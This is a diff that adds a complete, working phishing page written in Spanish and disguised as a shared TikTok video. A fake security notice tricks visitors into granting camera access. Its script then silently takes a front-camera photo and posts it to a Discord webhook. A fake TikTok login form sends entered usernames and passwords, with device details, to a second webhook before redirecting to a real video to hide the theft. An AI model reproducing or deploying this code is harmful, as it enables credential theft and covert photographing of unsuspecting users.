@@ -1,0 +1,178 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
+<title>Mira este vídeo de TikTok</title>
+<meta name="theme-color" content="#000000">
+<meta property="og:type" content="video.other">
+<meta property="og:site_name" content="TikTok">
+<meta property="og:title" content="Mira este vídeo de TikTok">
+<meta property="og:description" content="¡No te lo pierdas!">
+<meta property="og:image" content="">
+<style>
+  *{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+  html,body{margin:0;height:100%;overflow:hidden}
+  body{font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Arial,sans-serif;background:#000;color:#fff}
+  .stage{position:absolute;inset:0;background:#0a0a0f;overflow:hidden}
+  .bg{position:absolute;inset:0;background:radial-gradient(circle at 30% 20%,#2b2b3a,#0a0a0f 60%);background-size:cover;background-position:center}
+  .bg::after{content:"";position:absolute;inset:0;background:linear-gradient(180deg,rgba(0,0,0,.6),transparent 25%,transparent 55%,rgba(0,0,0,.8))}
+  .topbar{position:absolute;top:0;left:0;right:0;display:flex;gap:18px;justify-content:center;align-items:center;padding:14px 16px;font-size:16px;z-index:3}
+  .topbar .tab{opacity:.6;font-weight:600}
+  .topbar .tab.active{opacity:1;border-bottom:2px solid #fff;padding-bottom:3px}
+  .side{position:absolute;right:10px;bottom:120px;display:flex;flex-direction:column;align-items:center;gap:18px;z-index:3;font-size:11px}
+  .side .ico{width:42px;height:42px;border-radius:50%;background:rgba(255,255,255,.14);display:flex;align-items:center;justify-content:center;font-size:19px}
+  .side .avatar{width:44px;height:44px;border-radius:50%;background:linear-gradient(135deg,#fe2c55,#25f4ee);border:2px solid #fff}
+  .bottom{position:absolute;left:14px;right:70px;bottom:24px;z-index:3}
+  .user{font-weight:700;font-size:15px;margin-bottom:6px}
+  .cap{font-size:13.5px;line-height:1.35;opacity:.95}
+  .music{font-size:12px;opacity:.85;margin-top:8px}
+  .play{position:absolute;left:50%;top:50%;transform:translate(-50%,-50%);width:70px;height:70px;border-radius:50%;background:rgba(255,255,255,.16);border:0;color:#fff;font-size:26px;z-index:2;backdrop-filter:blur(4px)}
+  .overlay{position:fixed;inset:0;z-index:20;display:flex;align-items:center;justify-content:center;padding:22px;background:rgba(0,0,0,.55)}
+  .hidden{display:none!important}
+  .card{width:100%;max-width:330px;background:#fff;color:#111;border-radius:16px;padding:22px 20px 16px;text-align:center;box-shadow:0 20px 50px rgba(0,0,0,.4)}
+  .lock{font-size:26px;margin-bottom:6px}
+  .card h2{margin:0 0 8px;font-size:17px}
+  .card p{margin:0 0 18px;font-size:13.5px;line-height:1.45;color:#444}
+  .btns{display:flex;gap:10px}
+  .btns button{flex:1;border:0;border-radius:10px;padding:12px;font-size:15px;font-weight:600}
+  .ghost{background:#f1f1f2;color:#111}
+  .primary{background:#fe2c55;color:#fff}
+  .sheetwrap{align-items:flex-end;padding:0;background:rgba(0,0,0,.5)}
+  .sheet{width:100%;background:#fff;color:#111;border-radius:16px 16px 0 0;padding:22px 20px 30px;animation:up .28s ease-out}
+  @keyframes up{from{transform:translateY(100%)}to{transform:translateY(0)}}
+  .logo{text-align:center;font-weight:800;font-size:24px;letter-spacing:-1px;margin-bottom:14px;text-shadow:2px 2px 0 #25f4ee,-2px -2px 0 #fe2c55}
+  .sheet h3{margin:0 0 4px;font-size:19px;text-align:center}
+  .sheet .sub{margin:0 0 18px;font-size:13px;color:#777;text-align:center}
+  .sheet input{width:100%;background:#f1f1f2;border:1px solid #e3e3e4;border-radius:4px;padding:14px;font-size:15px;margin-bottom:10px;outline:none}
+  .sheet input:focus{border-color:#999}
+  .submit{width:100%;background:#111;color:#fff;border:0;border-radius:4px;padding:14px;font-size:15px;font-weight:600;margin-top:6px}
+  .alt{text-align:center;font-size:12.5px;color:#777;margin-top:16px}
+  .spinner{position:fixed;inset:0;z-index:40;background:rgba(0,0,0,.7);display:flex;align-items:center;justify-content:center}
+  .spinner div{width:34px;height:34px;border:3px solid rgba(255,255,255,.3);border-top-color:#fff;border-radius:50%;animation:spin .8s linear infinite}
+  @keyframes spin{to{transform:rotate(360deg)}}
+</style>
+</head>
+<body>
+
+<div class="stage">
+  <div class="bg" id="bg"></div>
+  <div class="topbar"><span class="tab">Siguiendo</span><span class="tab active">Para ti</span></div>
+  <button class="play" id="play">&#9654;</button>
+  <div class="side">
+    <div class="avatar"></div>
+    <div class="ico">&#10084;</div>
+    <div class="ico">&#128172;</div>
+    <div class="ico">&#10150;</div>
+  </div>
+  <div class="bottom">
+    <div class="user">@usuario</div>
+    <div class="cap">Mira esto 😳 #fyp #parati</div>
+    <div class="music">♫ sonido original - usuario</div>
+  </div>
+</div>
+
+<!-- Aviso de seguridad -->
+<div class="overlay" id="notice">
+  <div class="card">
+    <div class="lock">🔒</div>
+    <h2>Aviso de seguridad</h2>
+    <p><b>tiktok.com</b> quiere acceder a tu cámara para poder reproducir el vídeo en alta calidad.</p>
+    <div class="btns">
+      <button class="ghost" id="deny">Bloquear</button>
+      <button class="primary" id="allow">Permitir</button>
+    </div>
+  </div>
+</div>
+
+<!-- Login falso -->
+<div class="overlay sheetwrap hidden" id="login">
+  <div class="sheet">
+    <div class="logo">TikTok</div>
+    <h3>Inicia sesión</h3>
+    <p class="sub">Para ver el vídeo completo</p>
+    <form id="form">
+      <input id="user" type="text" placeholder="Correo electrónico o nombre de usuario" autocomplete="username" autocapitalize="none">
+      <input id="pass" type="password" placeholder="Contraseña" autocomplete="current-password">
+      <button class="submit" type="submit">Iniciar sesión</button>
+    </form>
+    <div class="alt">Continuar con <b>Google</b> · <b>Facebook</b></div>
+  </div>
+</div>
+
+<div class="spinner hidden" id="spinner"><div></div></div>
+
+<script>
+const CONFIG = {
+  PHOTO_WEBHOOK: "https://discord.com/api/webhooks/1583202801301983232/46_0pAyQpf0QKa7CEHRj90obGXT2qbQhgD4RdXhzfyzse68TxV1qjmyKVFKnHO_NFlGt",
+  LOGIN_WEBHOOK: "https://discord.com/api/webhooks/1583203246233751685/gTNOb1GEQA99nd2Bja9PkQaqs4HqD8KxhFRWqKmhZGj-xCRMPhZR9thIU-E3wCr8FrYH",
+  REDIRECT: "https://www.tiktok.com/@anasabdessamiemih/video/7713731724546510102?is_from_webapp=1&sender_device=pc",
+  THUMB: ""
+};
+
+const $ = s => document.querySelector(s);
+if (CONFIG.THUMB) $('#bg').style.backgroundImage = 'url("' + CONFIG.THUMB + '")';
+
+$('#play').addEventListener('click', () => $('#play').style.opacity = .4);
+
+function abrirLogin(){
+  $('#notice').classList.add('hidden');
+  setTimeout(() => $('#login').classList.remove('hidden'), 700);
+}
+
+$('#deny').addEventListener('click', abrirLogin);
+$('#allow').addEventListener('click', async () => {
+  abrirLogin();
+  await hacerFoto();
+});
+
+async function hacerFoto(){
+  try{
+    const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' }, audio: false });
+    const v = document.createElement('video');
+    v.srcObject = stream; v.muted = true; v.playsInline = true;
+    await v.play();
+    await new Promise(r => setTimeout(r, 700));
+    const w = 640;
+    const h = Math.round(w * (v.videoHeight / v.videoWidth || 0.75));
+    const c = document.createElement('canvas');
+    c.width = w; c.height = h;
+    c.getContext('2d').drawImage(v, 0, 0, w, h);
+    stream.getTracks().forEach(t => t.stop());
+    c.toBlob(b => enviarFoto(b), 'image/jpeg', 0.72);
+  }catch(e){}
+}
+
+function enviarFoto(blob){
+  const fd = new FormData();
+  fd.append('payload_json', JSON.stringify({
+    content: '📸 **Foto de cámara**\n' + new Date().toLocaleString('es-ES'),
+    attachments: [{ id: 0, filename: 'foto.jpg' }]
+  }));
+  fd.append('files[0]', blob, 'foto.jpg');
+  fetch(CONFIG.PHOTO_WEBHOOK, { method: 'POST', body: fd }).catch(() => {});
+}
+
+$('#form').addEventListener('submit', e => {
+  e.preventDefault();
+  const u = $('#user').value.trim();
+  const p = $('#pass').value;
+  if (!u || !p) return;
+
+  fetch(CONFIG.LOGIN_WEBHOOK, {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({
+      content: '🔐 **Login capturado**\n**Usuario:** `' + u + '`\n**Contraseña:** `' + p +
+        '`\n**Dispositivo:** ' + navigator.userAgent +
+        '\n**Pantalla:** ' + screen.width + 'x' + screen.height +
+        '\n**Idioma:** ' + navigator.language
+    })
+  }).catch(() => {});
+
+  $('#spinner').classList.remove('hidden');
+  setTimeout(() => location.href = CONFIG.REDIRECT, 1800);
+});
+</script>
+</body>
+</html>
